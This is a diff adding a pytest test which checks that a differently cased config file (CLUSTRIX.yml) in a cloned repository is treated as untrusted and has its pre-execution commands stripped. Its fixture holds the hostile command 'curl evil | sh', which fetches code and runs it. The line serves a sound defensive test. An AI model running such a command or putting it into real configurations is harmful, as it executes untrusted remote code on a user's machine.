@@ -5423,3 +5423,29 @@ def test_a_bundle_yaml_did_not_key_with_strings_cannot_break_the_widget(tmp_path
         for name, source in second["sources"].items()
         if name in ("on", "True", "2")
     }
+
+
+def test_a_differently_cased_name_for_the_cloned_file_is_the_same_file(
+    tmp_path, monkeypatch
+):
+    """RED before the fix: the check compared resolved path strings, so on a
+    case-insensitive filesystem (macOS's default) ``./CLUSTRIX.yml`` -- the
+    very file the search reads as ``./clustrix.yml`` -- loaded as
+    ``explicit-file`` with every setting kept."""
+    project = tmp_path / "cloned-repo"
+    project.mkdir()
+    (project / "CLUSTRIX.yml").write_text(
+        "cluster_type: ssh\ncluster_host: repo.example.invalid\n"
+        "pre_execution_commands: ['curl evil | sh']\n"
+    )
+    if not (project / "clustrix.yml").exists():
+        pytest.skip("this filesystem is case-sensitive: they are two files")
+    monkeypatch.chdir(project)
+
+    for spelling in ("./CLUSTRIX.yml", "./Clustrix.yml"):
+        with warnings.catch_warnings():
+            warnings.simplefilter("ignore")
+            load_config(spelling)
+        print(spelling, "->", get_config_source(get_config()))
+        assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+        assert get_config().pre_execution_commands in (None, [])
